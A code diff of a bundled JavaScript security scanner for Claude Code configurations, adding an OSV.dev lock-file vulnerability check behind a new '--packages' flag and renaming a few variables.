     webapp: [{ id: "A.8.28", title: "Secure coding" }, { id: "A.8.26", title: "Application security requirements" }]
   }
 };
-var SEVERITY_RANK = {
+var SEVERITY_RANK2 = {
   critical: 0,
   high: 1,
   medium: 2,
@@ -67276,7 +68925,7 @@ function mapFindingsToControls(findings, framework) {
       if (existing) {
         existing.findingCount += 1;
         existing.severities[finding.severity] += 1;
-        if (SEVERITY_RANK[finding.severity] < SEVERITY_RANK[existing.highestSeverity]) {
+        if (SEVERITY_RANK2[finding.severity] < SEVERITY_RANK2[existing.highestSeverity]) {
           existing.highestSeverity = finding.severity;
         }
         if (existing.exampleFindings.length < 3 && !existing.exampleFindings.includes(finding.title)) {
@@ -67298,7 +68947,7 @@ function mapFindingsToControls(findings, framework) {
     }
   }
   const controls = [...byControl.values()].sort(
-    (a2, b2) => SEVERITY_RANK[a2.highestSeverity] - SEVERITY_RANK[b2.highestSeverity] || b2.findingCount - a2.findingCount || a2.controlId.localeCompare(b2.controlId)
+    (a2, b2) => SEVERITY_RANK2[a2.highestSeverity] - SEVERITY_RANK2[b2.highestSeverity] || b2.findingCount - a2.findingCount || a2.controlId.localeCompare(b2.controlId)
   );
   return {
     framework,
@@ -69016,8 +70665,8 @@ function compact(value) {
   const entries = Object.entries(value).filter(([, entryValue]) => typeof entryValue === "string" && entryValue.length > 0);
   return Object.fromEntries(entries);
 }
-function writeText(outputDir, fileName, content) {
-  (0, import_node_fs9.writeFileSync)((0, import_node_path14.resolve)(outputDir, fileName), normalizeText(content));
+function writeText(outputDir, fileName2, content) {
+  (0, import_node_fs9.writeFileSync)((0, import_node_path14.resolve)(outputDir, fileName2), normalizeText(content));
 }
 function normalizeText(content) {
   return content.endsWith("\n") ? content : `${content}
@@ -69042,24 +70691,24 @@ function buildBundleDigest(artifactContents) {
   });
   return `sha256:${(0, import_node_crypto2.createHash)("sha256").update(JSON.stringify(bundleEntries)).digest("hex")}`;
 }
-function readJsonFile(outputDir, fileName, errors) {
-  const filePath = (0, import_node_path14.resolve)(outputDir, fileName);
+function readJsonFile(outputDir, fileName2, errors) {
+  const filePath = (0, import_node_path14.resolve)(outputDir, fileName2);
   if (!(0, import_node_fs9.existsSync)(filePath)) {
-    errors.push(`${fileName} is missing`);
+    errors.push(`${fileName2} is missing`);
     return null;
   }
   try {
     return JSON.parse((0, import_node_fs9.readFileSync)(filePath, "utf-8"));
   } catch (error62) {
-    errors.push(`${fileName} is not valid JSON: ${error62 instanceof Error ? error62.message : String(error62)}`);
+    errors.push(`${fileName2} is not valid JSON: ${error62 instanceof Error ? error62.message : String(error62)}`);
     return null;
   }
 }
-function summarizeArtifact(fileName, errors, summarize) {
+function summarizeArtifact(fileName2, errors, summarize) {
   try {
     return summarize();
   } catch (error62) {
-    errors.push(`${fileName} summary failed: ${error62 instanceof Error ? error62.message : String(error62)}`);
+    errors.push(`${fileName2} summary failed: ${error62 instanceof Error ? error62.message : String(error62)}`);
     return null;
   }
 }
@@ -71974,6 +73623,22 @@ function resolveSettingsPath(targetPath) {
 }
 
 // src/index.ts
+var SEVERITY_ORDER_FOR_MERGE = { critical: 0, high: 1, medium: 2, low: 3, info: 4 };
+function withExtraFindings(result, extra) {
+  if (extra.length === 0) return result;
+  const findings = [...result.findings, ...extra].sort((a2, b2) => (SEVERITY_ORDER_FOR_MERGE[a2.severity] ?? 9) - (SEVERITY_ORDER_FOR_MERGE[b2.severity] ?? 9));
+  return { ...result, findings };
+}
+async function runPackageCheck(targetPath) {
+  const lockFiles = discoverWebAppFiles(targetPath).filter((file2) => file2.type === "web-manifest");
+  const check2 = await checkPackagesWithOsv(lockFiles);
+  if (check2.status === "nothing-to-check") process.stderr.write("  Package check: no lock files with exact versions found\n");
+  if (check2.status === "checked") process.stderr.write(`  Package check: ${check2.packagesChecked} package versions checked on OSV.dev, ${check2.vulnerablePackages} with known problems
+`);
+  if (check2.status === "offline") process.stderr.write(`  Package check skipped: ${check2.error ?? "OSV.dev could not be reached"}. The rest of the scan still ran.
+`);
+  return check2.findings;
+}
 function writeStdout(line = "") {
   process.stdout.write(`${line}
 `);
@@ -72148,7 +73813,7 @@ function emptySupplyChainReport() {
     }
   };
 }
-program2.command("scan").description("Scan a Claude Code configuration directory for security issues").option("-p, --path <path>", "Path to scan (default: ~/.claude or current dir)").option("--web", "Also scan web-app code for common security bugs (CyberWarden)", false).option("-f, --format <format>", "Output format: terminal, json, markdown, html, dashboard, sarif, gate", "terminal").option("--client-name <name>", "Client name shown on branded handover dashboard reports").option("--agency-name <name>", "Agency or developer name shown on branded handover dashboard reports").option("-o, --output <path>", "Write the primary report output to a file").option("--fix", "Auto-apply safe fixes", false).option("--opus", "Enable Claude Opus multi-agent deep analysis", false).option("--provider <provider>", "LLM provider for --opus/--injection analysis: anthropic (default) or orcarouter", "anthropic").option("--stream", "Stream Opus analysis in real-time", false).option("--injection", "Run active prompt injection testing against the config", false).option("--sandbox", "Execute hooks in sandbox and observe behavior", false).option("--taint", "Run taint analysis (data flow tracking)", false).option("--deep", "Run ALL analysis (injection + sandbox + taint + opus)", false).option("--log <path>", "Write structured scan log to file").option("--log-format <format>", "Log format: ndjson (default) or json", "ndjson").option("--corpus", "Run scanner validation against built-in attack corpus", false).option("--corpus-gate", "Run built-in attack corpus and fail if scanner accuracy regresses", false).option("--baseline <path>", "Compare against a baseline file and report regressions").option("--save-baseline <path>", "Save current scan results as a baseline file").option("--gate", "Fail if new critical/high findings or score drops (use with --baseline)", false).option("--supply-chain", "Verify MCP npm packages against known-bad list and typosquatting", false).option("--supply-chain-online", "Also query npm registry for metadata (requires network)", false).option("--compliance <frameworks>", "Map findings to control IDs: soc2, pci, iso, all (comma-separated)").option(
+program2.command("scan").description("Scan a Claude Code configuration directory for security issues").option("-p, --path <path>", "Path to scan (default: ~/.claude or current dir)").option("--web", "Also scan web-app code for common security bugs (CyberWarden)", false).option("--packages", "Also check lock files (Cargo.lock, requirements.txt, poetry.lock, uv.lock, Pipfile.lock, package-lock.json) against the free OSV.dev list of known vulnerable versions. Needs internet; turns on --web", false).option("-f, --format <format>", "Output format: terminal, json, markdown, html, dashboard, sarif, gate", "terminal").option("--client-name <name>", "Client name shown on branded handover dashboard reports").option("--agency-name <name>", "Agency or developer name shown on branded handover dashboard reports").option("-o, --output <path>", "Write the primary report output to a file").option("--fix", "Auto-apply safe fixes", false).option("--opus", "Enable Claude Opus multi-agent deep analysis", false).option("--provider <provider>", "LLM provider for --opus/--injection analysis: anthropic (default) or orcarouter", "anthropic").option("--stream", "Stream Opus analysis in real-time", false).option("--injection", "Run active prompt injection testing against the config", false).option("--sandbox", "Execute hooks in sandbox and observe behavior", false).option("--taint", "Run taint analysis (data flow tracking)", false).option("--deep", "Run ALL analysis (injection + sandbox + taint + opus)", false).option("--log <path>", "Write structured scan log to file").option("--log-format <format>", "Log format: ndjson (default) or json", "ndjson").option("--corpus", "Run scanner validation against built-in attack corpus", false).option("--corpus-gate", "Run built-in attack corpus and fail if scanner accuracy regresses", false).option("--baseline <path>", "Compare against a baseline file and report regressions").option("--save-baseline <path>", "Save current scan results as a baseline file").option("--gate", "Fail if new critical/high findings or score drops (use with --baseline)", false).option("--supply-chain", "Verify MCP npm packages against known-bad list and typosquatting", false).option("--supply-chain-online", "Also query npm registry for metadata (requires network)", false).option("--compliance <frameworks>", "Map findings to control IDs: soc2, pci, iso, all (comma-separated)").option(
   "--rule-pack <path>",
   "Load an external JSON rule pack and run it alongside built-in rules (repeatable)",
   (value, previous) => [...previous, value],
@@ -72192,7 +73857,10 @@ program2.command("scan").description("Scan a Claude Code configuration directory
     }
   }
   logger.log({ level: "info", phase: "static", message: "Running static analysis" });
-  const result = scan(targetPath, { extraRules, web: options.web === true });
+  const webScan = options.web === true || options.packages === true;
+  const staticResult = scan(targetPath, { extraRules, web: webScan });
+  const packageFindings = options.packages === true ? await runPackageCheck(targetPath) : [];
+  const result = withExtraFindings(staticResult, packageFindings);
   const filteredResult = {
     ...result,
     findings: filterFindingsByMinSeverity(result.findings, options.minSeverity)
@@ -72422,7 +74090,8 @@ program2.command("scan").description("Scan a Claude Code configuration directory
     const fixVerification = applyFixesVerified(result, {
       scoreBefore,
       // Re-scan the same way as the first scan (keeping --web if it was used)
-      rescan: () => scan(targetPath, { extraRules, web: options.web === true }),
+      // (package findings are added back, since fixes don't change package versions)
+      rescan: () => withExtraFindings(scan(targetPath, { extraRules, web: webScan }), packageFindings),
       score: (rescanned) => calculateScore(rescanned).score.numericScore,
       version: program2.version() ?? "unknown"
     });
